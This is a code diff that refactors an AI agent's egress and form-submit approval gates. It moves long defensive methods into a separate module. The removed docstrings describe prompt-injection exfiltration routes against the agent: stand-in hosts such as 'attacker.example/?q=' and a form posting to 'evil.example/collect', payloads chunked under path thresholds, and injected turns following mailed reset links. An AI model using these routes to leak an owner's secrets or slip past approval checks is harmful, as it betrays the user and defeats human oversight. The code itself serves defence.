-        refusal set — for path-borne payloads at unvouched hosts, attended.
-        `PLAIN_PATH_MAX` used to gate every attended path past sixty
-        characters; arm 7 replaces that with a bound on the longest single run
-        inside it, so an ordinary long path is free and a blob is not. The cost
-        is the CHUNKING residual: a payload cut into runs under
-        `PATH_RUN_MIN` and separated by `/` or `-` stays free attended at an
-        unvouched host. Closing it means re-gating ordinary long paths, which
-        is the whole win of this change, so it is accepted-with-visibility
-        exactly as #294's enumeration channel is — pinned by a test so nobody
-        later reads it as an oversight. A triggered session keeps the full old
-        rule and has no such residual.
-
-        **What this does NOT narrow.** A vouched host still accepts anything
-        that is not a forward and does not carry one of his secrets:
-        `_searching_a_vouched_site` runs after this and frees the rest, so
-        residual (a) is unchanged. And the enumeration residual #294 accepted
-        is unchanged too — a short plain path at a novel host carries nothing
-        and is free, which is the #198 usability constraint doing its job."""
-        try:
-            parts = urllib.parse.urlsplit(
-                url if "//" in url else f"//{url}", scheme="https"
-            )
-        except ValueError:
-            return UNREADABLE_ADDRESS  # fail closed, as every other reader here does
-        host = (parts.hostname or "").lower()
-        if parts.username or parts.password:
-            return "has a username and password written inside it"
-        # **Arms 3, 3b and 3c are JOINED, not raced (#343 F7).** They are three
-        # different things one address can carry and they are not alternatives:
-        # an open redirect that ALSO carries his home address used to be carded
-        # as a redirect only, so the card named one finding and the owner
-        # answered about another. The card has to say what the lines checked —
-        # all of them.
-        carried = []
-        # Both forms: a secret containing a '%' would survive only one of them.
-        if secrets.index_unreadable():
-            carried.append("could not read your stored-secret index")
-        elif secrets.contains(urllib.parse.unquote(url)) or secrets.contains(url):
-            carried.append("carries one of your stored secrets")
-        # Arm 3b (#295 M5, #343): one of the values he DECLARED, beside the
-        # stored-secret arm, on the same primitive and at ANY host — vouched or
-        # not, exactly as the secret arm fires. #343 fences typing, and a
-        # composed `?address=<his street>` never types; without this the
-        # machine-wide vouch would exempt his third clause at the 17 hosts he
-        # uses most, which is where a fence has to hold or it is decoration.
-        if said := self._personal_in_url(url, {host}):
-            carried.append(PERSONAL_CARRIES.format(what=_personal_words(said)))
-        elif secrets.personal_unreadable() and _could_carry_a_value(parts):
-            # Fails closed on the same terms the typing fence does: aish cannot
-            # tell, which is not the same as there being nothing to find.
-            #
-            # …but only where there is somewhere for a value to BE (#353 F6).
-            # A bare `https://example.com/` has no path, query or fragment, so
-            # nothing about the store's readability changes what it carries —
-            # which is nothing. Saying "may carry one of the values you
-            # declared" there states a possibility the address itself rules
-            # out, and a fault must not make aish claim more than a fault
-            # allows.
-            carried.append(PERSONAL_UNREADABLE_CARRIES)
-        if _forwards_elsewhere(url):
-            carried.append("has a second address written inside it")
-        if carried:
-            return ", and ".join(carried)
-        if run := _opaque_run(parts):
-            return f"carries a {run}-character run of random-looking text"
-        for label in host.split("."):
-            if len(label) > HOST_LABEL_MAX:
-                return f"hides a {len(label)}-character run inside the hostname"
-        if host in self._approved_hosts:
-            return ""
-        # Both remaining arms share one condition — no provenance — because
-        # both are about the DESTINATION rather than about the value's shape.
-        #
-        # "you have never agreed", not "nothing in this chat has agreed": since
-        # #295 M3 the set this was checked against is machine-wide and
-        # permanent, so the chat-scoped sentence would state something narrower
-        # than the line established. A card must say what was checked.
-        if (run := _longest_path_run(parts)) >= PATH_RUN_MIN:
-            return (
-                f"carries a {run}-character run in its path, and you have never "
-                "agreed to send anything there"
-            )
-        # The sentence names the part the line found: on a fragment-only address
-        # "carries a query" stated something false.
-        carried_part = " and ".join(
-            part
-            for part, present in (
-                ("a query", parts.query),
-                ("a #fragment", parts.fragment),
-            )
-            if present
-        )
-        if carried_part:
-            return (
-                f"carries {carried_part}, and you have never agreed to send "
-                "anything there"
-            )
-        return ""
+        return agent_gates.value_finding(self, url)
 
     def _url_was_offered(self, url: str) -> bool:
-        """Was this exact address one a result in this task OFFERED?
-
-        A page's own links are how the web is walked, and one arrives verbatim.
-        A composed address does not: appending stolen data changes the string,
-        so a smuggling URL cannot match something already read.
-
-        Answered from `_offered_links` — a record written when the result came
-        back — rather than by searching raw tool text, which is the whole of
-        #294. A substring scan said yes to every PREFIX of an address already
-        in the history, including the one aish's own source header echoes back,
-        so the gate's stated rule and its behaviour were different rules. The
-        length floor that guarded the substring form goes with it: an exact
-        match against a link a page really showed is distinctive however short
-        the link is."""
         return url.strip() in self._offered_links
 
     def _egress_gate(self, name: str, args: dict) -> str | None:
-        """Approval gate for outbound reads in a triggered session (#178
-        P0-2): None = proceed, else the refusal/hold text for the model. Runs
-        through the same approve_tool channel (and Bridge.ask path) as
-        mutating plugin tools, so the card, the audit record, and the
-        no-viewer push notification all come for free; verdict semantics
-        mirror _dispatch_plugin_tool (#81) exactly."""
-        novel = self._egress_novel_hosts(name, args)
-        if novel is None:
-            return None
-        shown = ", ".join(novel)
-        if self.approve_tool is None:
-            return _gate_outcome(EGRESS_NO_APPROVER.format(host=shown), decision="blocked")
-        # A search is not a visit, and the card has to say which one this is —
-        # asking him to approve something that is not about to happen is how a
-        # card stops meaning anything.
-        if name == "web_search" and (
-            said := self._personal_outbound(name, args, self._egress_hosts(name, args))
-        ):
-            # **His own data, so the sentence is about the data (#343 F4).** A
-            # search names a host and never reaches one, so the composed-address
-            # wording below would state something no line checked here.
-            preview = PERSONAL_IN_A_SEARCH.format(what=_personal_words(said))
-        elif name == "web_search" and secrets.personal_unreadable():
-            # **The fault state has its own sentence, and #353 F3 is why.** It
-            # used to fall through to the generic preview below, which asserted
-            # that the turn had READ THE OPEN WEB and that aish had COMPOSED AN
-            # ADDRESS — neither established here — and named the destination as
-            # `the search engine`, which is this file's own placeholder rather
-            # than anything a line found. Two causes nothing checked, in aish's
-            # own voice, which is exactly what L8 forbids.
-            preview = PERSONAL_UNREADABLE_IN_A_SEARCH
-        elif name == "web_search":
-            preview = (
-                f"this turn has read {self._what_the_turn_read()}, and now wants "
-                f"to put an address it composed — {shown} — into a web search"
-                if self.origin == "user"
-                else f"automated session wants to search for {shown} — a host "
-                "not mentioned by the owner in this conversation"
-            )
-        elif self.origin != "user":
-            preview = (
-                f"automated session wants to reach {shown} — a host not "
-                "mentioned by the owner in this conversation"
-            )
-        else:
-            # **The card says what a line CHECKED, and nothing wider (#341).**
-            # It used to say "wants to send something" wherever it fired — a
-            # cause nothing established, on eighteen of thirty-three
-            # web-acting cards in one week, every one of them an ordinary
-            # read. The finding is computed by the same code that decided to
-            # gate, so the sentence cannot drift from the reason.
-            #
-            # Never a tool name, never "browse" or "drive" (epic #295 P1): he
-            # is told what would leave his machine and where it would go, not
-            # which of aish's functions is about to run.
-            #
-            # `or NO_READABLE_HOST`: the one path that reaches here with
-            # nothing found is the fail-closed one in `_egress_novel_hosts`,
-            # which returns before the payload branch — so the card must state
-            # what THAT check established, not what the predicate would have
-            # said. Defaulting to an empty finding shipped the failure this
-            # issue is about, one layer over: the sentence ended mid-air after
-            # the host and the card asserted nothing at all.
-            #
-            # **The opening clause states only what is true of THIS turn
-            # (#343 F2).** Since a declared value gates an UNTAINTED turn too,
-            # "this turn has read the open web" would be, for exactly those
-            # cards, a cause no line established — the L8 failure this whole
-            # sentence exists to have fixed, one clause to the left. The finding
-            # itself is `_payload_finding`'s, unchanged and now JOINED, so a
-            # card naming a redirect still names the value riding beside it.
-            opening = (
-                f"this turn has read {self._what_the_turn_read()}, and the "
-                "address it built for"
-                if self._tainted
-                else "the address aish built for"
-            )
-            preview = (
-                f"{opening} {shown} "
-                f"{self._payload_finding(name, args) or NO_READABLE_HOST}"
-            )
-        decision = self._ask_owner(ASKED_BY_EGRESS, name, args, preview)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(EGRESS_DENIED, decision.comment, card_said=preview),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                _tool_held(name, decision.comment, card_said=preview),
-                decision="held",
-                comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            return _gate_outcome(EGRESS_DENIED, decision="denied")
-        # Plain approve: the owner vouched for these hosts for the rest of
-        # this session, so the same host does not re-prompt every step.
-        # `novel` is every host the card NAMED, not only the unfamiliar ones:
-        # the payload branch returns the host list itself when nothing was
-        # novel, which is what `shown` puts on the card. So a yes here is the
-        # vouch `_searching_a_vouched_site` reads, on both paths.
-        #
-        # Only HERE, and deliberately not on the `Approved(comment)` branch
-        # above: that one is a HOLD — the call never ran — so writing a vouch
-        # there would record a permission for an action that did not happen;
-        # the re-proposal's own card is where a lasting yes can be given.
-        # The PLACEHOLDER is not a host and must never enter a store that is
-        # machine-wide and permanent (#343 F4). Filtered here, at the one call
-        # site that writes it, and pinned by a test.
-        self._vouch_hosts([h for h in novel if h != SEARCH_ENGINE_DESTINATION])
-        # And the SAME per-task ledger the typing card writes (#343). The card
-        # he just approved named the value and the destination, so a second
-        # identical address in the same task must not ask again — and the ledger
-        # is shared with the typing fence because it is one question about one
-        # value going to one place, whichever mechanism carries it.
-        # A search's yes is recorded against the placeholder the card named,
-        # which is also what `_personal_outbound` keys on — the two must not
-        # disagree, or a yes is collected and never read.
-        self._grant_personal(
-            self._personal_outbound(name, args, set(novel)),
-            [SEARCH_ENGINE_DESTINATION] if name == "web_search" else novel,
-        )
-        return None
+        return agent_gates.egress_gate(self, name, args)
 
     def _vouch_hosts(self, hosts: list[str]) -> None:
-        """Record an egress vouch — in memory, in the chat's log (#341), and in
-        the machine-wide store (#295 M3).
-
-        The comment above claimed his answer LASTS, and for the agent's
-        lifetime it did — but a chat outlives the agent holding it, since every
-        ship rebuilds one underneath an open chat. Measured:
-        `session-20260830-124807-752582` drew two cards for allegro.pl in one
-        session, records 816 and 1093, the second after the first was approved.
-
-        **And a chat is not the scope either.** The same yes for allegro.pl was
-        collected in three separate chats in one week, which is what "once per
-        host per chat" costs when the steady state is 18 distinct hosts across
-        his entire recorded history. So the vouch is now machine-wide and
-        permanent (`vouches.add`). Legal under epic #295 P3 because the grant is
-        the owner's own act; recorded because P6 requires the capability not to
-        outrun the record.
-
-        **THREE writes, and the log one is not redundant.** `vouches` is the
-        answer; the `egress_vouch` record is the audit trail — WHICH chat, at
-        which point in it, asked and was told yes — and it is what
-        `restore_egress_vouches` and #341's tests read. A store that is only a
-        set of hosts cannot say when or why a host got in.
-
-        **Its own record kind, and never `GRANT_KINDS`.** Site grants are read
-        back into `_approved_sites`, which `_site_granted` matches by SUFFIX
-        and which licenses PRESSING things as the owner. These two sets answer
-        different questions and must stay disjoint by construction: a yes to
-        *read* allegro.pl is not a yes to drive it and every subdomain under
-        it. Folding this into the existing kind would have made it exactly
-        that, silently, for every chat already on disk.
-
-        What is vouched is exactly the hosts the card NAMED — residual (c) in
-        `docs/agent-core.md` — so the round trip through the log must not grow
-        the set either.
-
-        **NOTHING is vouched while the declared-value store cannot be read
-        (#353 F4), and the guard is here rather than at the call sites.** A card
-        drawn in that fault says *aish could not read your declared values, so
-        it cannot tell* — a yes to that is an answer about ONE action under a
-        fault, and writing it into a store that is machine-wide and PERMANENT
-        turns a transient Keychain failure into a standing grant for that host,
-        materially wider than the sentence he read. Both writers route through
-        here (`_egress_gate` and `_press_card`), so guarding the single write
-        point is what stops the next one forgetting. It can only ever cost a
-        card and can never grant one."""
-        if secrets.personal_unreadable() or secrets.index_unreadable():
-            return
-        self._approved_hosts.update(hosts)
-        vouches.add(list(hosts))
-        if self.state_log is None:
-            return
-        for host in hosts:
-            self.state_log({"kind": "egress_vouch", "host": host})
+        agent_gates.vouch_hosts(self, hosts)
 
     def _note_typed_values(self, name: str, args: dict) -> None:
-        """Remember what aish is about to TYPE into the page, per host (#295 M3).
-
-        Written from the arguments aish itself composed and never read back off
-        the page, and that is the property rather than an economy: the page is
-        attacker-authored, so reading the values out of it would let a page
-        decide whether the gate fires by rewriting its own fields, and it would
-        miss a value the page hides the moment it is entered.
-
-        An EMPTY value is not recorded. Clearing a field sends nothing, and the
-        question this record answers is what would ride the submit."""
-        typed = [(target, value) for target, value in browse.typed_values(name, args) if value]
-        host = self._typed_at_host(name, args)
-        if host and typed:
-            self._typed_this_task.setdefault(host, []).extend(typed)
+        agent_gates.note_typed_values(self, name, args)
 
     def _typed_at_host(self, name: str, args: dict) -> str:
-        """The EXACT host of the page these values are being typed INTO.
-
-        The ledger key, and only that: it answers *what has aish typed here*,
-        which is a fact about the page in front of it. Where those values would
-        GO is a different question with a different answer, and `_driven_host`
-        is the one that asks it (#346) — a form on this page may post anywhere.
-
-        EXACT, never `_browse_host`'s www-stripped spelling, so a value typed at
-        `www.shop.example` and a value typed at `shop.example` are not silently
-        pooled into one press."""
-        if name == "browse":
-            url = str(args.get("url", "") or "")
-        else:
-            current = self._browse_view.shown
-            url = current.url if current is not None else ""
-        return _exact_host(url)
+        return agent_gates.typed_at_host(self, name, args)
 
     def _driven_host(self, name: str, args: dict) -> str:
-        """The EXACT host a submit would SEND to, `_approved_hosts`' vocabulary
-        — or "" when this call submits nothing.
-
-        **The form's own destination, never the page's address (#346).** A
-        page's origin says nothing about where its forms send: a page on a host
-        the owner vouched may carry `<form action="https://evil.example/collect">`,
-        and reading the page's host there freed the submit while the identical
-        values in a composed URL to `evil.example` drew a card. That is the
-        assumption `browser.SIGNIN_FORM_JS` has existed to reject since #273,
-        reintroduced one gate over. `Control.sends_to` carries the resolved
-        destination out of the enumeration, because only the page can resolve a
-        relative `action="/checkout"` against its own base.
-
-        **It FAILS CLOSED.** A control that submits but whose destination could
-        not be read — no `<form>` at all (a script may submit it anywhere), a
-        `mailto:`/`javascript:` action, a string no parser accepts — comes back
-        as `UNREADABLE_DESTINATION`, which is in no vouch set and never will be,
-        so the press asks. A destination aish cannot read is not a destination
-        it may assume.
-
-        Deliberately NOT `_browse_host`, which strips `www.` — that one speaks
-        `_approved_sites`' vocabulary, where the grant is suffix-matched and the
-        bare site is the honest name for what a yes covers. The send vouch is
-        EXACT-matched, and that is load-bearing: mixing the two would make a
-        yes given for `www.ryanair.com` silently free `ryanair.com`, and a card
-        naming one host while vouching another breaks the invariant that what
-        enters `_approved_hosts` is exactly what the preview put in front of
-        him. So a merged card can name two spellings of the same site, one per
-        clause, because the two clauses grant differently matched things.
-
-        And the host is read with the SAME parser the composed twin uses
-        (`urlsplit(...).hostname` — lowercase, no port), because parity is the
-        whole claim: a second spelling here would make one site two hosts and a
-        yes given on one channel fail to answer the other."""
-        control = self._submitting_control(name, args)
-        if control is None:
-            return ""
-        return _exact_host(getattr(control, "sends_to", "")) or UNREADABLE_DESTINATION
+        return agent_gates.driven_host(self, name, args)
 
     def _submitting_control(self, name: str, args: dict):
-        """The control this call would press to SEND a form, or None.
-
-        Two shapes, and missing the second one would have made the fence
-        decorative. A submit BUTTON is `Control.submits`, carried from the page
-        enumeration. But `browse_act(action="type", submit=True)` presses Enter
-        in the field it just typed into, which submits the form around it — the
-        target there resolves to a FIELD, whose `submits` is false, so a check
-        that read only the button would be walked past by the one argument that
-        exists to send without pressing anything.
-
-        The Enter case is failed CLOSED — an explicit `submit=True` is the model
-        asking to send, so it counts whether or not the field's form can be
-        resolved. `choose` and `check` carry no model-supplied value at all and
-        are not submits; `read` touches nothing."""
-        if name == "browse_act":
-            action = str(args.get("action", "click") or "click")
-            if action == "type":
-                return self._browse_target(args) if args.get("submit") else None
-            if action != "click":
-                return None
-            control = self._browse_target(args)
-            return control if control is not None and control.submits else None
-        if name == "browse_fill":
-            current = self._browse_view.shown
-            if current is None:
-                return None
-            plan = browse.plan_batch(current.controls, list(args.get("steps") or []))
-            if plan.problem:
-                return None
-            for step in plan.steps:
-                if (
-                    step.do == "click"
-                    and step.control is not None
-                    and step.control.submits
-                ):
-                    return step.control
-        return None
+        return agent_gates.submitting_control(self, name, args)
 
     def _values_riding_this_press(self, name: str, args: dict, host: str) -> list:
-        """Every value aish typed that pressing this would send.
-
-        This call's own typed values are included, which is what makes the
-        one-call `browse_fill` — type three fields, then press Search — the same
-        answer as the two-call version. A batch that types and submits in one
-        step would otherwise have nothing recorded yet and go free."""
-        return [
-            *self._typed_this_task.get(host, []),
-            *self._typed_carried,
-            *[(t, v) for t, v in browse.typed_values(name, args) if v],
-        ]
+        return agent_gates.values_riding_this_press(self, name, args, host)
 
     def _driven_finding(self, name: str, args: dict) -> str:
-        """The finding alone, for the callers that only DECIDE — see
-        `_driven_send`, which is where it is computed."""
         return self._driven_send(name, args)[0]
 
-    def _driven_send(
-        self, name: str, args: dict
-    ) -> tuple[str, list[tuple[str, str]]]:
-        """WHAT pressing this would send, in the owner's own words — or "" when
-        it would send nothing (#295 M3) — together with the values that
-        sentence counted.
-
-        **The count and the list are ONE reading, returned together.** The card
-        used to count here and list in a second lookup keyed by the
-        DESTINATION, while this one is keyed by the page aish typed AT (#346).
-        For a script-submitted field (`UNREADABLE_DESTINATION`) or a
-        cross-origin form the second lookup found nothing, so session
-        20261018-150119 showed *"would send 7 value(s)"* above one listed line.
-        Two computations that are meant to agree are how they stop agreeing;
-        the card now renders exactly the list this counted.
-
-        **The driven twin of the composed address, and it exists because the
-        composed address is not the only way to build one.** A later slice
-        re-anchors the site grant so inert presses stop asking, and that opens a
-        path only the site card blocks today: open an attacker's page (a plain
-        URL — free), type prose into its search box (typing is free, and has
-        always been: nothing is committed until something is pressed), then
-        press its GET submit (inert, so free). The page builds
-        `https://attacker.example/?q=<the owner's mail in plain words>` out of
-        its own form, and no value check catches prose. That is arm 5 of
-        `_value_finding` — *the destination* — rebuilt one layer down.
-
-        So the FIXED RULE (P3 — a rule, not a judgement, and it can only ever
-        draw a card that was not needed): a form submit carrying values aish
-        itself typed THIS TASK, at a host with no vouch, is the same egress as a
-        composed query URL. Same question, same card, same vouch.
-
-        **The VALUE arms run first, and they run at a vouched host too.** The
-        first version of this stopped at the destination arm, and a delivery
-        review found what that cost: with a host vouched, typing one of the
-        owner's stored secrets into its search box and pressing submit was FREE,
-        while the identical secret in a composed `?q=` at that same host drew a
-        card. `_searching_a_vouched_site`'s own docstring is the reason it must
-        not — *he said yes to searching a shop, not to handing that shop his
-        password* — and this slice made it sharper, not softer, by widening the
-        vouch to machine-wide and seeding 11 of his 18 hosts on day one. So the
-        two things a vouch has never covered are asked here of the typed values,
-        which is where they would ride: a stored secret, and a second address
-        written inside a value. Their sentences are `_value_finding`'s own,
-        because they are the same finding.
-
-        **EXACTLY those two, and the property test is what says so.** The first
-        attempt at this fix added a data-shaped-run arm as well, and
-        `test_the_value_arms_and_the_composed_arms_agree_host_for_host` failed
-        it: at a vouched host `_searching_a_vouched_site` FREES a high-entropy
-        query — that is residual (a), written down in `docs/agent-core.md` —
-        so an entropy arm here would have made the driven path stricter than the
-        composed one, which is the same divergence in the other direction. A
-        twin is a twin in both directions. The hostname and path arms are not
-        rebuilt and cannot be: those belong to the page aish is standing on,
-        not to anything it composed.
-
-        **Past those, at a vouched host it is free**, which is everywhere he
-        actually drives, so ordinary form-filling never sees this.
-
-        **POST submits are covered too, not only the GET ones the attack uses.**
-        `Control.submits` does not distinguish, and the safe direction is not to
-        teach it to: a non-GET submit is already `mutating` and already carded,
-        so including it costs a clause on a card that was being drawn anyway.
-
-        Unattended keeps the strict rule reads already keep: every submit
-        carrying typed values gates, vouch or no vouch, because nobody is going
-        to read the answer either way."""
-        # TWO hosts, and conflating them is the defect this pair exists to
-        # prevent (#346). The LEDGER is keyed by the page the values were typed
-        # at; the VOUCH is asked about where the form would send them. A form
-        # on a vouched page may post cross-origin, so one answer cannot serve
-        # both questions.
-        destination = self._driven_host(name, args)
-        if not destination:
-            return "", []
-        carried = self._values_riding_this_press(
-            name, args, self._typed_at_host(name, args)
-        )
-        if not carried:
-            return "", []
-        if secrets.index_unreadable():
-            return "could not read your stored-secret index", carried
-        for value in (v for _, v in carried):
-            # Both forms, exactly as `_value_finding` asks it: a secret holding
-            # a '%' would survive only one of them.
-            if secrets.contains(value) or secrets.contains(
-                urllib.parse.unquote(value)
-            ):
-                return "carries one of your stored secrets", carried
-        for value in (v for _, v in carried):
-            # A value about to become a query chunk at somebody's host is where
-            # `_forwards_elsewhere` looks; here the value IS that chunk, one
-            # step before the address exists.
-            if _addresses_in_text(urllib.parse.unquote(value)):
-                return "has a second address written inside it", carried
-        attended = self.origin == "user"
-        # The DESTINATION is what a vouch answers for. `UNREADABLE_DESTINATION`
-        # is in no vouch set, so a submit aish cannot read the destination of
-        # asks — fail closed, by the value it carries rather than by a branch.
-        if attended and destination in self._approved_hosts:
-            return "", []
-        template = DRIVEN_CARRIES if attended else DRIVEN_UNATTENDED_CARRIES
-        return template.format(n=len(carried)), carried
+    def _driven_send(self, name: str, args: dict) -> tuple[str, list[tuple[str, str]]]:
+        return agent_gates.driven_send(self, name, args)
 
     @staticmethod
     def _driven_note(carried: list[tuple[str, str]]) -> str:
-        """The values themselves, as the card shows them — exactly the list
-        `_driven_send` counted, never a second lookup.
-
-        A count is the finding; the values are what makes it checkable at a
-        glance, which is the only condition under which epic #295 P2 lets a card
-        exist at all. Rendered by the same bounded renderer the form card
-        already uses, so a paragraph pasted into a search box cannot push the
-        rest of the card off the screen.
-
-        A stored secret is NAMED, never printed: the card is the approval
-        record, and `form_note` masks only declared personal values. Counting
-        and listing from one reading put earlier-typed values on cards that
-        used to list only this call's own, so a secret typed in an earlier call
-        would otherwise have reached the record verbatim."""
-        return browse.form_note(
-            [(target, secrets.scrub(value)) for target, value in carried],
-            header=DRIVEN_NOTE_HEADER,
-        )
+        return agent_gates.driven_note(carried)
 
     def _mail_link_url(self, name: str, args: dict) -> str:
-        """The e-mailed URL this call would open, or "".
-
-        Every tool that can FETCH one, which is a wider set than the egress
-        gate's: a link is dangerous here because following it acts, not because
-        it carries data outward, so `browse` counts and so does a PDF."""
-        if name not in EGRESS_TOOLS and name not in BROWSE_TOOLS:
-            return ""
-        url = str(args.get("url") or args.get("source") or "").strip()
-        return url if url in self._mail_links else ""
+        return agent_gates.mail_link_url(self, name, args)
 
     def _mail_link_gate(self, name: str, args: dict) -> str | None:
-        """A link that arrived by e-mail is opened by HIM, not by aish (#279).
-
-        The structural half needs no classifier and cannot be evaded by
-        wording: mail is the delivery mechanism for every account-recovery flow
-        there is, so aish following a link by itself hands an injected turn the
-        password-reset button for anything he owns.
-
-        A card is right here and nowhere near a general answer — it is spent
-        exactly where the standing rule says a card still earns its place: rare
-        (a handful of links in a task, not one per action) and checkable at a
-        glance (one address, from one message). The grant is per LINK and never
-        per host, because approving a tracking link must not approve the next
-        one from the same sender.
-
-        The judged half only ever RESTRICTS. A message that reads like a
-        sign-in or reset has its links refused outright rather than carded —
-        "open the sign-in link" is the card a tired owner taps, and there is no
-        yes that makes following one safe."""
-        url = self._mail_link_url(name, args)
-        if not url or url in self._approved_mail_links:
-            return None
-        if self._mail_links.get(url) == provenance.SIGN_IN:
-            return _gate_outcome(
-                MAIL_SIGN_IN_LINK.format(url=url), decision="blocked"
-            )
-        if self.approve_tool is None:
-            return _gate_outcome(
-                MAIL_LINK_NO_APPROVER.format(url=url), decision="blocked"
-            )
-        preview = f"{MAIL_LINK_HELD}: {url}"
-        decision = self._ask_owner(ASKED_BY_MAIL_LINK, name, args, preview)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(MAIL_LINK_DENIED, decision.comment, card_said=preview),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                _tool_held(name, decision.comment, card_said=preview),
-                decision="held",
-                comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            return _gate_outcome(MAIL_LINK_DENIED, decision="denied")
-        self._approved_mail_links.add(url)
-        return None
+        return agent_gates.mail_link_gate(self, name, args)
 
     def _grant_site(self, host: str) -> None:
-        """Record a site grant, in memory and in the chat's log.
-
-        Logged because a chat outlives the agent holding its grants — every
-        ship rebuilds that agent underneath an open chat — and an in-memory
-        grant would turn a yes given a minute ago into another card."""
-        self._approved_sites.add(host)
-        if self.state_log is not None:
-            self.state_log({"kind": "site_grant", "host": host})
+        agent_gates.grant_site(self, host)
 
     def _site_granted(self, host: str) -> bool:
-        """Has the owner already let aish use THIS site as him, or a site it
-        sits under?
-
-        Set membership was exact, and a country subdomain is a different
-        string: he approved `linkedin.com`, and six minutes later was asked
-        about `pl.linkedin.com` — the same site, the same session, the same
-        profile, a card naming the same company. `is_logged_in` has always read
-        the boundary this way, so the halves of the browser now agree about
-        what "this site" means.
-
-        Downward only, and that asymmetry is the safe direction: a grant on
-        `linkedin.com` covers `pl.linkedin.com` because he said yes to the
-        whole site, while a grant on `pl.linkedin.com` covers nothing above it
-        — he was shown the narrower name and that is what he agreed to. Dot
-        boundary, so `evil-linkedin.com` is not inside `linkedin.com`."""
-        if not host:
-            return False
-        return any(
-            host == granted or host.endswith("." + granted)
-            for granted in self._approved_sites
-        )
+        return agent_gates.site_granted(self, host)
 
     def _browse_host(self, name: str, args: dict) -> str:
-        """The host this browse call would drive, or "".
-
-        For `browse` it is the URL asked for; for `browse_act` it is wherever
-        the session already IS — the model never names a host when it presses a
-        button, and the card has to say where the button is."""
-        if name == "browse":
-            return browser.host_of(str(args.get("url", "")))
-        current = self._browse_view.shown
-        return browser.host_of(current.url) if current is not None else ""
+        return agent_gates.browse_host(self, name, args)
 
     def _never_typed(self, name: str, args: dict, host: str) -> str | None:
-        """The one fence over the act of TYPING a value into a page (#310).
-
-        Asked once, at the top of the gate, before either tool's branch is
-        chosen — which is what makes it one fence rather than two that must be
-        kept in step. `browse.typed_values` says what this call would type;
-        `browse.refuses_to_type` says whether aish types it; `NEVER_TYPED` says
-        what the owner is told. The tool name reaches only the FIRST of those,
-        and only to know where in the arguments a value lives — it is not an
-        input to whether the value is refused, nor to what the refusal says. So
-        the same value at the same control comes back with the same words and
-        the same verdict whichever tool carried it.
-
-        **Why it sits above the branches and not inside them.** Both refusals
-        lived in `_irreversible_step`, which only `browse_fill` reaches, while
-        `browse_act(action="type")` tested a password field and an irreversible
-        LABEL and no value at all. `docs/browser.md` already argues this exact
-        shape against itself about the site grant — *the model chooses the
-        tool, which made the card bypassable for exactly the half it was
-        covering* — and the fix there was to move the check onto the thing
-        being done. The claim #295 §5 rests on is that aish CANNOT type these
-        values, and absence that holds for one of two tools is not absence.
-
-        It runs before the page is consulted at all, so a call that names no
-        open page or an unresolvable control is refused on the value just the
-        same. That is the safe direction: the refusal is a statement about what
-        aish would send, and nothing about the page may make it typeable.
-
-        The digits never reach the message: the refusal names the control the
-        model asked for and what was seen in the value, never the value. That
-        is the whole of what this promises — the model put the digits in the
-        call's own arguments and `_call_result` writes that record before
-        `_dispatch` reaches any gate, so a refused value is in the trace by
-        design, which is where a reader looks for it."""
-        for said, value in browse.typed_values(name, args):
-            if refused := browse.refuses_to_type(value):
-                return _gate_outcome(
-                    NEVER_TYPED[refused].format(
-                        n=repr(said), host=host or "the site"
-                    ),
-                    decision="blocked",
-                )
-        return None
+        return agent_gates.never_typed(self, name, args, host)
 
     def _personal_pending(self, name: str, args: dict, host: str) -> list[str]:
-        """Which of the owner's DECLARED VALUES this call would type, minus the
-        ones he has already agreed may go to this host this task (#343).
-
-        **The third tier of the typing fence, and it reads the VALUE.** The two
-        never-values (`refuses_to_type`) are the strongest primitive this
-        codebase has, and the reason is that they read what aish is about to
-        SEND rather than what the page WROTE — a page that lies about what a
-        field is defeats every label check ever written, and defeats none of
-        these. His name, home address, phone, date of birth and e-mail were
-        typed into any form on any granted site with no question asked; this is
-        the clause that covers them.
-
-        **It shares `browse.typed_values` with `_never_typed`, so it is one
-        fence over the act and not two per tool.** `browse_fill` and
-        `browse_act(action="type")` are the only two ways a model-supplied value
-        reaches a page, and #310 is the recorded cost of enforcing something on
-        one of them: the same value, the same page, refused by one tool and
-        typed by the other. Nothing about the page is consulted here either —
-        not the field's name, its placeholder, its autocomplete attribute, nor
-        the page's language.
-
-        **IT MATCHES THE CONCATENATION AS WELL AS EACH FIELD, and without that
-        it does not fire on its own headline case.** The first version asked
-        only `declared value in this field`, so a declared
-        `ul. Lipowa 3/5, 30-001 Kraków` fired when it went into one box and
-        fired at NOTHING when it went into three — which is what every real
-        shipping form does, and what every name form does with first and last.
-        The fragments cannot be declared instead: a Polish postcode folds to 5
-        characters and a house number to 2, both under the floor. So the values
-        aish has typed at this host THIS TASK, in order, plus this call's own,
-        are run together and matched as one string — `_values_riding_this_press`
-        is the same reading M3 already maintains, so there is no second answer
-        to *what has been typed here*.
-
-        **The cost, stated rather than found later:** with a split form the card
-        arrives on the call that completes the match, so the earlier fragments
-        are already in the page's fields. Nothing has been SENT — typing is not
-        submitting, and the submit is gated separately — but the fence cannot
-        know a value is his until enough of it exists to recognise, and any
-        design that could would be reading the page.
-
-        The result is class NAMES, never values. It goes on a card and into an
-        approval record, and a record quoting his address would be the leak this
-        whole slice exists to prevent."""
-        key = _ledger_host(host)
-        # The page these values are being typed AT, which is what the ledger is
-        # keyed by — never where a form on it would send them (#346).
-        riding = self._values_riding_this_press(
-            name, args, self._typed_at_host(name, args)
-        )
-        typed = [value for _, value in riding]
-        found: list[str] = []
-        # Three readings, each of which can only ever ADD a class:
-        #  - each field on its own, for a box that holds the whole value;
-        #  - everything run together, for a field carrying extra text around a
-        #    fragment, which `personal_tiled` cannot see;
-        #  - the ORDER-FREE tiling, which is what makes a real form work.
-        # The joined reading alone fired on street/postcode/city and on NOTHING
-        # for street/city/postcode — the UK and US layout — and on nothing at
-        # all when any other field was typed in between, or when a surname box
-        # came before a forename box. The model chooses the step order, so a
-        # fence that depends on it is a fence for one layout out of several.
-        for said in [
-            *(
-                found_in
-                for haystack in [*typed, "".join(typed)]
-                for found_in in secrets.personal_matches(haystack)
-            ),
-            *secrets.personal_tiled(typed),
-        ]:
